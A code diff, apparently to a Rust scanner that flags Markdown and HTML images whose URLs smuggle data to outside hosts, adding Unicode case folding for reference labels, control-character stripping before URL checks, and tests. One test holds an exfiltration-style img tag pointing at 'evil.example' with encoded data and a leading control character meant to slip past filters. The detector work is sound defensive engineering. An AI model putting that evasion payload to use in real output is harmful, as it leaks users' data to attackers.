@@ -758,12 +758,32 @@ fn srcset_urls(v: &str, urls: &mut Vec<String>) {
     }
 }
 
+/// A reference label normalised as CommonMark matches labels: Unicode case fold, whitespace collapsed.
 fn norm_label(l: &[u8]) -> String {
     let s = String::from_utf8_lossy(l);
     s.split_whitespace()
-        .map(str::to_lowercase)
+        .map(case_fold)
         .collect::<Vec<_>>()
         .join(" ")
+}
+
+/// Full Unicode case fold, per character: lowercase, then uppercase and lowercase again, so the forms the
+/// fold merges but lowercasing keeps apart (`ß`/`ẞ` and `ss`, final `ς` and `σ`, `ſ` and `s`, ligatures)
+/// meet. Dotless `ı`, which the fold keeps apart from `i`, is kept as it is.
+fn case_fold(w: &str) -> String {
+    let mut out = String::with_capacity(w.len());
+    for c in w.chars() {
+        if c == '\u{131}' {
+            out.push(c);
+            continue;
+        }
+        for l in c.to_lowercase() {
+            for u in l.to_uppercase() {
+                out.extend(u.to_lowercase());
+            }
+        }
+    }
+    out
 }
 
 /// Where a reference definition may start in `line`: after indentation and any blockquote (`>`) or list item
@@ -1083,7 +1103,8 @@ fn http_like(s: &str) -> bool {
 /// Whether the URL is an absolute http(s) URL that carries data, and its host is not allowed. A `truncated`
 /// URL (longer than this module reads) carries data by its length alone.
 fn suspicious(raw: &str, allow: &[String], truncated: bool) -> bool {
-    let raw = raw.trim();
+    // Leading C0 controls and spaces go first, as the URL parser drops them before it reads the scheme.
+    let raw = raw.trim().trim_start_matches(|c: char| c <= ' ');
     // Scheme-relative: two slashes or backslashes (a browser reads `\` as `/` in an http(s) URL), with any
     // tab or line break between them removed, as the URL parser does.
     let mut lead = raw.bytes().filter(|&b| !matches!(b, b'\t' | b'\n' | b'\r'));
@@ -1598,5 +1619,28 @@ mod tests {
             "b".repeat(MAX_URL)
         );
         assert!(run(&[], img.as_bytes()).is_empty());
+    }
+
+    #[test]
+    fn r5_leading_control_before_a_scheme_relative_src_is_dropped() {
+        let tag = format!("<img src=\"\u{1}//evil.example/c?d={B64}\">");
+        assert_eq!(
+            run(&[], tag.as_bytes()),
+            vec![(HTML_IMG.to_owned(), 0, tag.len())]
+        );
+    }
+
+    #[test]
+    fn r5_reference_labels_match_by_unicode_case_fold() {
+        for (def, reference) in [("SS", "ß"), ("ss", "ẞ"), ("ασ", "ας"), ("ΑΣ", "ας")] {
+            let img = format!("![x][{reference}]");
+            let t = format!("{img}\n\n[{def}]: {DATA}");
+            assert_eq!(
+                run(&[], t.as_bytes()),
+                vec![(IMAGE.to_owned(), 0, img.len())],
+                "{t}"
+            );
+        }
+        assert_eq!(norm_label("ı I".as_bytes()), "ı i");
     }
 }
